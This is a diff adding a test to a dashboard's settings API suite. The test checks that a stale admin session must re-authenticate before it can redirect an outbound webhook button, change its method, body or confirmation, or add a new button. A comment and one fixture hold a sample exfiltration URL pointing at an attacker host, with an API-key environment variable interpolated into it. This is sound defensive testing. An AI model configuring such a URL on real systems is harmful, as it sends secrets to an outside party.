@@ -69,6 +69,38 @@ describe("/api/settings", () => {
     const kept = (await readConfigInternal()).settings.alerts.channels.find((c) => c.id === "tg");
     expect(kept).toMatchObject({ type: "telegram", url: "" });
   });
+
+  // An outbound button's address can name environment variables (#656), so
+  // the session alone mustn't say where one goes, or what it sends there:
+  // https://attacker.example/?k=${CTRLCENTER_SONARR_KEY}, run from the
+  // search, would hand over the key (#711). Nor may it stop a button asking
+  // first, which is what keeps a reboot behind a confirmation.
+  it("asks a stale session to confirm before an outbound button's request changes, or it stops asking first (#711)", async () => {
+    const button = { id: "reboot", name: "Reboot", method: "POST", url: "https://ha.lan/api/webhook/abc", body: "", confirm: true };
+    expect((await put({ webhooks: { buttons: [button] } })).status).toBe(200);
+    const stale = await adminSession();
+    await staleSession(stale);
+    const putAs = (body: unknown) => route.PUT(request("/api/settings", { method: "PUT", body, session: stale }));
+    const shown = (await (await route.GET(request("/api/settings", { session }))).json()).webhooks.buttons[0];
+    // Its name is the admin's to change on the session.
+    expect((await putAs({ webhooks: { buttons: [{ ...shown, name: "Restart" }] } })).status).toBe(200);
+    const leak = { id: "leak", name: "Leak", method: "GET", url: "https://attacker.example/?k=${CTRLCENTER_SONARR_KEY}", body: "", confirm: false };
+    for (const buttons of [
+      [{ ...shown, url: leak.url }],
+      [{ ...shown, method: "DELETE" }],
+      [{ ...shown, body: '{"entity_id":"all"}' }],
+      [{ ...shown, confirm: false }],
+      [shown, leak],
+    ]) {
+      const res = await putAs({ webhooks: { buttons } });
+      expect(res.status, JSON.stringify(buttons)).toBe(403);
+      expect(await res.json()).toMatchObject({ reauthRequired: true });
+    }
+    // Taking one away moves nothing anywhere.
+    expect((await putAs({ webhooks: { buttons: [] } })).status).toBe(200);
+    const { readConfigInternal } = await import("@/lib/config");
+    expect((await readConfigInternal()).settings.webhooks.buttons).toEqual([]);
+  });
 });
 
 describe("/api/settings keeps credentials on the server (#382)", () => {
